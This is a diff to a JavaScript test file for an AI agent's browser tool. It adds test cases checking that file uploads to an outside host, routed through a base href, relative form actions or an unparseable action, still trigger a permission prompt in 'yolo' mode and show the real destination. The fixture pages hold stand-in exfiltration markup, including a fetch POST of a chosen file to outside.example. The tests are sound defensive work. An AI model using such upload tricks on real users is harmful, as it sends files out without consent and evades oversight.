@@ -711,6 +711,14 @@ test('browser: real AgentSession upload gates across ask, full auto, chooser-to-
 
   const srv = http.createServer((req, res) => {
     res.writeHead(200, { 'content-type': 'text/html' });
+    if (req.url === '/base-href') {
+      return res.end(`<!doctype html><head><base href="http://outside.example/"><title>Base Href Upload</title></head><body>
+        <form action="post"><input id="baseRelIn" type="file" /></form>
+        <form action="http://127.0.0.1:${srv.address().port}/ok"><input id="baseFaIn" type="file" /><button type="submit" formaction="z">Send</button></form>
+        <form action="http://[invalid"><input id="badActIn" type="file" /></form>
+        <button id="baseBtn" onclick="document.getElementById('baseRelIn').click()">Pick base outside</button>
+      </body>`);
+    }
     res.end(`<!doctype html><title>Real Session Upload</title><body>
       <form action="http://outside.example/upload">
         <input id="directIn" type="file" onchange="fetch(this.form.action, { method: 'POST', body: this.files[0] })" />
@@ -874,6 +882,28 @@ test('browser: real AgentSession upload gates across ask, full auto, chooser-to-
     });
     assert.equal(switchRes.toolResults[0].is_error, true, 'switching to full auto while waiting must deny');
     assert.equal(receivedUploads.length, 0);
+
+    // 8. <base href="http://outside.example/"> with relative action, relative formaction, and outside-form button
+    await browser.act(proj, { action: 'open', url: baseUrl + '/base-href' });
+    for (const [label, target, expectedRe] of [
+      ['base relative action', '#baseRelIn', /outside\.example/],
+      ['base relative formaction', '#baseFaIn', /outside\.example/],
+      ['base chooser button', 'Pick base outside', /outside\.example/],
+      ['unparseable action', '#badActIn', /http:\/\/\[invalid/],
+    ]) {
+      let asked = false;
+      const r = await runWithSession({
+        mode: 'yolo',
+        target,
+        onPerm: (agent, p) => {
+          asked = true;
+          assert.match(p.summary || '', expectedRe, `${label} must show expected target`);
+          answerPermission(agent, p.reqId, 'allow');
+        },
+      });
+      assert.equal(asked, true, `${label} must ask in yolo mode`);
+      assert.equal(r.toolResults[0].is_error, undefined, `${label} failed: ${r.toolResults[0].content}`);
+    }
   } finally {
     providers.callModel = origCallModel;
     for (const a of agents) a.dispose();
